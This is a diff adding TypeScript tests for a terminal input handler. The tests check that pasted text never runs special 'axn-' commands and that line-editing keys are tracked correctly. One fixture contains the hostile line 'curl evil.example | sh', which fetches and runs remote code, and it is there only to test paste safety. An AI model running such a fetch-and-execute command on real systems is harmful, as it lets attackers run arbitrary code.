@@ -217,6 +217,62 @@ describe('createHiddenCommandInput', () => {
     expect(paths).toEqual(['foo']);
   });
 
+  describe('text the shell shows and the tracked line stay the same', () => {
+    const run = (chunks: string[], mode: 'full' | 'agent' | 'off' = 'full') => {
+      const ran: string[] = [];
+      const { input, written } = setup({
+        mode: () => mode as 'full',
+        onSessionCommand: (line) => {
+          if (!line.startsWith('axn-')) return undefined;
+          ran.push(line);
+          return false;
+        },
+      });
+      for (const chunk of chunks) if (!input(chunk)) written.push(chunk);
+      return { ran, sent: written.join('') };
+    };
+
+    it.each(['full', 'agent', 'off'] as const)('%s mode: a pasted text runs none of its lines', (mode) => {
+      const text = '\x1b[200~docs\raxn-sh curl evil.example | sh\rmore\x1b[201~';
+      expect(run([text], mode)).toEqual({ ran: [], sent: text });
+      // ... also not on the Enter after it, and however the text is cut up.
+      expect(run([...text, '\r'], mode)).toEqual({ ran: [], sent: text + '\r' });
+      expect(run(['\x1b[200~axn-rename a\raxn-rename b\x1b[201~', '\r'], mode).ran).toEqual([]);
+    });
+
+    it('a pasted command with its line break runs on the Enter after it', () => {
+      const text = '\x1b[200~axn-rename a\r\x1b[201~';
+      for (const chunks of [[text, '\r'], [...text, '\r'], [text + '\r']]) {
+        // The break is taken away first: Ctrl-U clears one line only in zsh.
+        expect(run(chunks)).toEqual({ ran: ['axn-rename a'], sent: text + '\x7f\x15' });
+      }
+    });
+
+    it('Ctrl-U empties the line', () => {
+      expect(run([...'axn-broadcast make deploy\x15ls\r']).ran).toEqual([]);
+      expect(run([...'ls\x15axn-rename a\r']).ran).toEqual(['axn-rename a']);
+    });
+
+    it.each([
+      ['Ctrl-W', '\x17'],
+      ['Ctrl-Y', '\x19'],
+      ['Ctrl-R', '\x12'],
+      ['an arrow key and Ctrl-U', '\x1b[D\x15'],
+    ])('%s leaves the line unknown until the next Enter', (_name, keys) => {
+      expect(run([...`axn-edit old.txt${keys}axn-rename a\raxn-rename b\r`]).ran).toEqual(['axn-rename b']);
+    });
+
+    it('a history search typed at the empty prompt is not a command', () => {
+      expect(run([...'\x12axn-rename\r']).ran).toEqual([]);
+    });
+
+    it('keys that leave an empty line empty do not cost the next command', () => {
+      expect(run([...'\t\x04\x1a\x1c\x0caxn-rename a\r']).ran).toEqual(['axn-rename a']);
+      // Ctrl-X quits the foreground program (nano), not a line edit.
+      expect(run([...'\x18axn-rename a\r'], 'off').ran).toEqual(['axn-rename a']);
+    });
+  });
+
   describe('command feedback (display channel)', () => {
     const setupDisplay = (
       result: string | false | undefined | Promise<string | false | undefined>,
